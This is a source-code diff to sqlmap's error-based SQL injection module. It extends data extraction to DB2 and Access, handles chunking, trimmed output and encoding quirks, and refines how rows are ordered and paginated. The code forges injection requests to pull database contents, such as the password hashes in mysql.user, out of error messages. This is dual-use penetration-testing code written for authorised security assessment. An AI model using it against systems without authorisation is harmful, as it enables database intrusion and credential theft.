@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -15,9 +15,11 @@ from lib.core.bigarray import BigArray
 from lib.core.common import Backend
 from lib.core.common import calculateDeltaSeconds
 from lib.core.common import dataToStdout
+from lib.core.common import decodeIdentificator
 from lib.core.common import decodeDbmsHexValue
 from lib.core.common import extractRegexResult
 from lib.core.common import firstNotNone
+from lib.core.common import flattenValue
 from lib.core.common import getConsoleWidth
 from lib.core.common import getPartRun
 from lib.core.common import getTechnique
@@ -26,11 +28,15 @@ from lib.core.common import hashDBRetrieve
 from lib.core.common import hashDBWrite
 from lib.core.common import incrementCounter
 from lib.core.common import initTechnique
+from lib.core.common import isDBMSVersionAtLeast
 from lib.core.common import isListLike
 from lib.core.common import isNumPosStrValue
 from lib.core.common import listToStrValue
+from lib.core.common import maskNested
+from lib.core.common import stripOrderBy
 from lib.core.common import unArrayizeValue
 from lib.core.common import wasLastResponseHTTPError
+from lib.core.common import zeroDepthSearch
 from lib.core.compat import xrange
 from lib.core.convert import decodeHex
 from lib.core.convert import getUnicode
@@ -45,13 +51,15 @@ from lib.core.enums import HASHDB_KEYS
 from lib.core.enums import HTTP_HEADER
 from lib.core.exception import SqlmapDataException
 from lib.core.settings import CHECK_ZERO_COLUMNS_THRESHOLD
+from lib.core.settings import DUMP_SCALAR_REGEX
 from lib.core.settings import MAX_ERROR_CHUNK_LENGTH
+from lib.core.settings import MAX_FAILED_ROWS
 from lib.core.settings import MIN_ERROR_CHUNK_LENGTH
-from lib.core.settings import NULL
 from lib.core.settings import PARTIAL_VALUE_MARKER
 from lib.core.settings import ROTATING_CHARS
 from lib.core.settings import SQL_SCALAR_REGEX
 from lib.core.settings import TURN_OFF_RESUME_INFO_LIMIT
+from lib.core.settings import UNICODE_ENCODING
 from lib.core.threads import getCurrentThreadData
 from lib.core.threads import runThreads
 from lib.core.unescaper import unescaper
@@ -65,7 +73,8 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
     rotator = 0
     partialValue = None
     threadData = getCurrentThreadData()
-    retVal = hashDBRetrieve(expression, checkConf=True)
+    hashDBKey = "%s%s%s" % (conf.hexConvert or "", field if field and field in (conf.binaryFields or []) else "", expression)  # Note: otherwise, (possibly corrupted) value of a plain retrieval would be resumed
+    retVal = hashDBRetrieve(hashDBKey, checkConf=True)
 
     if retVal and PARTIAL_VALUE_MARKER in retVal:
         partialValue = retVal = retVal.replace(PARTIAL_VALUE_MARKER, "")
@@ -74,7 +83,7 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
 
     threadData.resumed = retVal is not None and not partialValue
 
-    if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD)) and kb.errorChunkLength is None and not chunkTest and not kb.testMode:
+    if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD, DBMS.DB2, DBMS.ACCESS)) and kb.errorChunkLength is None and not chunkTest and not kb.testMode:
         debugMsg = "searching for error chunk length..."
         logger.debug(debugMsg)
 
@@ -85,11 +94,13 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
 
             if Backend.isDbms(DBMS.ORACLE) or Backend.isDbms(DBMS.FIREBIRD):
                 testQuery = "RPAD('%s',%d,'%s')" % (testChar, current, testChar)
+            elif Backend.isDbms(DBMS.ACCESS):
+                testQuery = "STRING(%d,'%s')" % (current, testChar)
             else:
-                testQuery = "%s('%s',%d)" % ("REPEAT" if Backend.isDbms(DBMS.MYSQL) else "REPLICATE", testChar, current)
+                testQuery = "%s('%s',%d)" % ("REPEAT" if Backend.getIdentifiedDbms() in (DBMS.MYSQL, DBMS.DB2) else "REPLICATE", testChar, current)
                 # chunk length is the channel's CHAR capacity (hex-independent); a hex-wrapped probe doubles
                 # the length and mis-detects (pins to the minimum), so probe plain even under --hex
-                testQuery = "SELECT %s" % testQuery
+                testQuery = "SELECT %s%s" % (testQuery, FROM_DUMMY_TABLE.get(Backend.getIdentifiedDbms(), ""))
 
             result = unArrayizeValue(_oneShotErrorUse(testQuery, chunkTest=True))
             seen.add(current)
@@ -111,26 +122,34 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
             kb.errorChunkLength = 0
 
     if retVal is None or partialValue:
+        repeated = False
+        chunkLength = kb.errorChunkLength
+
         try:
             while True:
                 check = r"(?si)%s(?P<result>.*?)%s" % (kb.chars.start, kb.chars.stop)
                 trimCheck = r"(?si)%s(?P<result>[^<\n]*)" % kb.chars.start
+                chunked = False
 
                 if field:
                     nulledCastedField = agent.nullAndCastField(field)
 
-                    if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD)) and not any(_ in field for _ in ("COUNT", "CASE")) and kb.errorChunkLength and not chunkTest:
+                    if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD, DBMS.DB2, DBMS.ACCESS)) and not re.search(r"\bCOUNT\(|\bCASE\b", field) and chunkLength and not chunkTest:
                         extendedField = re.search(r"[^ ,]*%s[^ ,]*" % re.escape(field), expression).group(0)
                         if extendedField != field:  # e.g. MIN(surname)
                             nulledCastedField = extendedField.replace(field, nulledCastedField)
                             field = extendedField
-                        nulledCastedField = queries[Backend.getIdentifiedDbms()].substring.query % (nulledCastedField, offset, kb.errorChunkLength)
+                        nulledCastedField = re.sub(r"(?i) AS \w+\Z", "", nulledCastedField)  # Note: alias (e.g. TYPE_NAME(...) AS type_name) is not allowed inside of a function call
+                        nulledCastedField = queries[Backend.getIdentifiedDbms()].substring.query % (nulledCastedField, offset, chunkLength)
+                        chunked = True
 
                 # Forge the error-based SQL injection request
                 vector = getTechniqueData().vector
                 query = agent.prefixQuery(vector)
                 query = agent.suffixQuery(query)
-                injExpression = expression.replace(field, nulledCastedField, 1) if field else expression
+                injExpression = agent.replaceField(expression, field, nulledCastedField) if field else expression
+                if Backend.isDbms(DBMS.ACCESS) and not zeroDepthSearch(injExpression, " FROM "):    # Note: FROM is mandatory inside of a subquery there
+                    injExpression = re.sub(r"(?i)\ASELECT\s+", "", injExpression)
                 injExpression = unescaper.escape(injExpression)
                 injExpression = query.replace("[QUERY]", injExpression)
                 payload = agent.payload(newValue=injExpression)
@@ -162,6 +181,16 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
                         extractRegexResult(trimCheck, threadData.lastRedirectMsg[1] if threadData.lastRedirectMsg and threadData.lastRedirectMsg[0] == threadData.lastRequestUID else None)
                     )
 
+                    # Note: multi-byte characters take more space than the ones used for the calculation of the chunk length (e.g. EXTRACTVALUE() on MySQL)
+                    if trimmed and chunked and chunkLength > 1:
+                        chunkLength //= 2
+                        continue
+
+                    # Note: message is being cut at the character it can't represent (e.g. emoji or NUL on MariaDB), hence value has to be re-fetched in its hexadecimal form
+                    if trimmed is not None and chunked and not any((conf.hexConvert, conf.noCast)) and hasattr(queries[Backend.getIdentifiedDbms()], "hex"):
+                        retVal = "%s\\xff" % (retVal or "")
+                        break
+
                     if trimmed:
                         if not chunkTest:
                             warnMsg = "possible server trimmed output detected "
@@ -179,14 +208,30 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
                             else:
                                 output = output.rstrip()
 
-                if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD)):
+                if output is not None:
+                    Request.checkInband(payload)
+                elif not chunkTest and not kb.testMode and not kb.bruteMode and (not Request.checkInband() or not repeated):
+                    repeated = True     # Note: response could have been a temporary one (e.g. overloaded server), while otherwise value would be silently lost
+                    continue
+
+                # Note: Firebird represents all control and non-ASCII bytes inside of its error message in form of #xNN (e.g. #xc5#xa1)
+                if output and Backend.isDbms(DBMS.FIREBIRD):
+                    output = re.sub(r"(?:#x[0189a-f][0-9a-f])+", lambda match: getUnicode(decodeHex(match.group(0).replace("#x", "")), conf.encoding or UNICODE_ENCODING), output)
+
+                # Note: H2 escapes special characters inside of its error message (e.g. newline as \000a, while backslashes and double quotes are being doubled)
+                elif output and Backend.isDbms(DBMS.H2) and isDBMSVersionAtLeast("2"):
+                    output = re.sub(r"(?i)\\\\|\"\"|\\(?:\+([0-9a-f]{6})|([0-9a-f]{4}))", lambda match: decodeHex(match.group(match.lastindex).zfill(8)).decode("utf-32-be", "replace") if match.lastindex else match.group(0)[0], output)
+
+                if any(Backend.isDbms(dbms) for dbms in (DBMS.MYSQL, DBMS.MSSQL, DBMS.SYBASE, DBMS.ORACLE, DBMS.FIREBIRD, DBMS.DB2, DBMS.ACCESS)):
                     if offset == 1:
                         retVal = output
                     else:
                         retVal += output if output else ''
 
-                    if output and kb.errorChunkLength and len(output) >= kb.errorChunkLength and not chunkTest:
-                        offset += kb.errorChunkLength
+                    # Note: characters outside of BMP (e.g. emoji) are counted as two in UTF-16 (e.g. SUBSTRING() on Microsoft SQL Server)
+                    # and ones being possibly decoded from a longer HTML entity (e.g. value itself containing &nbsp;) as (up to) ten
+                    if output and chunkLength and sum(10 if ord(_) > 127 or _ in "<>&\"'" else 1 for _ in output) >= chunkLength and not chunkTest:
+                        offset += chunkLength
                     else:
                         break
 
@@ -205,22 +250,26 @@ def _oneShotErrorUse(expression, field=None, chunkTest=False):
                     break
         except:
             if retVal is not None:
-                hashDBWrite(expression, "%s%s" % (retVal, PARTIAL_VALUE_MARKER))
+                hashDBWrite(hashDBKey, "%s%s" % (retVal, PARTIAL_VALUE_MARKER))
             raise
 
         retVal = decodeDbmsHexValue(retVal) if conf.hexConvert and not chunkTest else retVal
 
-        if isinstance(retVal, six.string_types):
-            retVal = htmlUnescape(retVal).replace("<br>", "\n")
+        if isinstance(retVal, six.string_types) and not conf.hexConvert:
+            # Note: textual pages are already HTML decoded at this point (i.e. '&lt;' is a part of the value itself)
+            if kb.disableHtmlDecoding or "text/" not in ((headers or {}).get(HTTP_HEADER.CONTENT_TYPE) or ""):
+                retVal = htmlUnescape(retVal)
+
+            retVal = retVal.replace("<br>", "\n")
 
             # Note: SQLite's error message of JSON_EXTRACT (e.g. "bad JSON path: '...'") quotes the (path) value by doubling its single quotes
-            if Backend.isDbms(DBMS.SQLITE) and not conf.hexConvert and "JSON_EXTRACT" in (getTechniqueData().vector or ""):
+            if Backend.isDbms(DBMS.SQLITE) and "JSON_EXTRACT" in (getTechniqueData().vector or ""):
                 retVal = retVal.replace("''", "'")
 
         retVal = _errorReplaceChars(retVal)
 
         if retVal is not None:
-            hashDBWrite(expression, retVal)
+            hashDBWrite(hashDBKey, retVal)
 
     else:
         _ = "(?si)%s(?P<result>.*?)%s" % (kb.chars.start, kb.chars.stop)
@@ -248,9 +297,9 @@ def _errorFields(expression, expressionFields, expressionFieldsList, num=None, e
         if "ROWNUM" in expressionFieldsList:
             expressionReplaced = expression
         else:
-            expressionReplaced = expression.replace(expressionFields, field, 1)
+            expressionReplaced = agent.replaceFields(expression, expressionFields, field)
 
-        output = NULL if emptyFields and field in emptyFields else _oneShotErrorUse(expressionReplaced, field)
+        output = " " if emptyFields and field in emptyFields else _oneShotErrorUse(expressionReplaced, field)
 
         if not kb.threadContinue:
             return None
@@ -281,7 +330,9 @@ def _errorReplaceChars(value):
     retVal = value
 
     if value:
-        retVal = retVal.replace(kb.chars.space, " ").replace(kb.chars.dollar, "$").replace(kb.chars.at, "@").replace(kb.chars.hash_, "#")
+        # Note: in a single pass, as otherwise a marker could be wrongly recognized between the two adjacent ones (e.g. 'qaqbqaq' with both 'qaq' and 'qbq' being markers)
+        _ = {kb.chars.space: " ", kb.chars.dollar: "$", kb.chars.at: "@", kb.chars.hash_: "#", kb.chars.backslash: "\\"}
+        retVal = re.sub('|'.join(_), lambda match: _[match.group(0)], retVal)
 
     return retVal
 
@@ -326,18 +377,14 @@ def errorUse(expression, dump=False):
     # entry at a time
     # NOTE: we assume that only queries that get data from a table can
     # return multiple entries
-    if not re.search(SQL_SCALAR_REGEX, expression, re.I) and ((dump and (conf.limitStart or conf.limitStop)) or (" FROM " in expression.upper() and ((Backend.getIdentifiedDbms() not in FROM_DUMMY_TABLE) or (Backend.getIdentifiedDbms() in FROM_DUMMY_TABLE and not expression.upper().endswith(FROM_DUMMY_TABLE[Backend.getIdentifiedDbms()]))) and ("(CASE" not in expression.upper() or ("(CASE" in expression.upper() and "WHEN use" in expression)))):
+    if not re.search(DUMP_SCALAR_REGEX if dump else SQL_SCALAR_REGEX, expression, re.I) and ((dump and (conf.limitStart or conf.limitStop)) or (" FROM " in expression.upper() and ((Backend.getIdentifiedDbms() not in FROM_DUMMY_TABLE) or (Backend.getIdentifiedDbms() in FROM_DUMMY_TABLE and not expression.upper().endswith(FROM_DUMMY_TABLE[Backend.getIdentifiedDbms()]))) and ("(CASE" not in expression.upper() or "WHEN use" in expression or " FROM " in maskNested(expression).upper()))):
         expression, limitCond, topLimit, startLimit, stopLimit = agent.limitCondition(expression, dump)
 
         if limitCond:
             # Count the number of SQL query entries output. NOTE: always COUNT(*) (row count); a single
             # field must NOT use COUNT(field) as that excludes NULLs and would drop NULL-valued rows from
             # the dump (e.g. a column whose value is NULL on some rows).
-            countedExpression = expression.replace(expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*', 1)
-
-            if " ORDER BY " in countedExpression.upper():
-                _ = countedExpression.upper().rindex(" ORDER BY ")
-                countedExpression = countedExpression[:_]
+            countedExpression = stripOrderBy(agent.replaceField(expression, expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*'))
 
             _, _, _, _, _, _, countedExpressionFields, _ = agent.getFields(countedExpression)
             count = unArrayizeValue(_oneShotErrorUse(countedExpression, countedExpressionFields))
@@ -370,11 +417,28 @@ def errorUse(expression, dump=False):
                     value = []  # for empty tables
                 return value
 
+            if startLimit and startLimit >= stopLimit:  # Note: nothing left past the offset
+                return []
+
             if isNumPosStrValue(count) and int(count) > 1:
                 # NOTE: the ORDER BY clause is deliberately NOT stripped here. This path fetches each column
                 # of a row in a separate LIMIT/OFFSET query, so dropping ORDER BY would let the per-column
                 # offsets resolve to different physical rows and silently misalign cells across the row. Huge
                 # tables are handled cheaply and safely by keyset (seek) pagination (see plugins/generic/entries.py).
+                # For the same reason it has to be added if missing (e.g. in 'SELECT user,authentication_string FROM mysql.user'
+                # retrieval of a single column can be done by using an index, thus having a different order of rows).
+                if len(expressionFieldsList) > 1 and Backend.getIdentifiedDbms() in (DBMS.MYSQL, DBMS.PGSQL, DBMS.SQLITE) and not re.search(r"(?i)\bORDER BY\b|\bDISTINCT\b", expression) and not any(_.isdigit() for _ in expressionFieldsList):
+                    ordered = "%s ORDER BY %s" % (expression, ','.join(re.sub(r"(?i) AS \w+\Z", "", _) for _ in expressionFieldsList))
+                    countField = queries[Backend.getIdentifiedDbms()].count.query % '*'
+
+                    # Note: values of some types can't be ordered (e.g. JSON on PostgreSQL)
+                    if _oneShotErrorUse("SELECT %s FROM (%s LIMIT 1) x" % (countField, ordered), countField) == '1':
+                        expression = ordered
+
+                # Note: sorting (by the order of retrieval itself) prevents Oracle from using a different access path for each of the columns
+                elif len(expressionFieldsList) > 1 and Backend.isDbms(DBMS.ORACLE) and not re.search(r"(?i)\bORDER BY\b|\bDISTINCT\b", expression):
+                    expression = "%s ORDER BY ROWNUM" % expression
+
                 numThreads = min(conf.threads, (stopLimit - startLimit))
 
                 threadData = getCurrentThreadData()
@@ -399,7 +463,7 @@ def errorUse(expression, dump=False):
                     for field in expressionFieldsList:
                         if _oneShotErrorUse("SELECT COUNT(%s) FROM %s" % (field, kb.dumpTable)) == '0':
                             emptyFields.append(field)
-                            debugMsg = "column '%s' of table '%s' will not be " % (field, kb.dumpTable)
+                            debugMsg = "column '%s' of table '%s' will not be " % (decodeIdentificator(field), decodeIdentificator(kb.dumpTable))
                             debugMsg += "dumped as it appears to be empty"
                             logger.debug(debugMsg)
 
@@ -442,6 +506,9 @@ def errorUse(expression, dump=False):
                                     threadData.shared.value.append(threadData.shared.buffered[0][1])
                                     del threadData.shared.buffered[0]
 
+                                if not kb.dumpTable and threadData.shared.counter >= MAX_FAILED_ROWS and all(_ is None for _ in flattenValue([threadData.shared.value, [_[1] for _ in threadData.shared.buffered]])):
+                                    break
+
                     runThreads(numThreads, errorThread)
 
                 except KeyboardInterrupt:
@@ -451,11 +518,15 @@ def errorUse(expression, dump=False):
                     logger.warning(warnMsg)
 
                 finally:
-                    threadData.shared.value.extend(_[1] for _ in sorted(threadData.shared.buffered))
+                    if not (abortedFlag and conf.api and kb.dumpTable):  # Note: next page of rows continues after the last retrieved one, hence there must be no gaps
+                        threadData.shared.value.extend(_[1] for _ in sorted(threadData.shared.buffered))
                     value = threadData.shared.value
                     kb.suppressResumeInfo = False
 
     if not value and not abortedFlag:
+        if Backend.getIdentifiedDbms() in (DBMS.MSSQL, DBMS.ORACLE):
+            expression = stripOrderBy(expression)  # Note: can't be used inside of a (non-limited) subquery
+
         value = _errorFields(expression, expressionFields, expressionFieldsList)
 
     if value and isListLike(value):
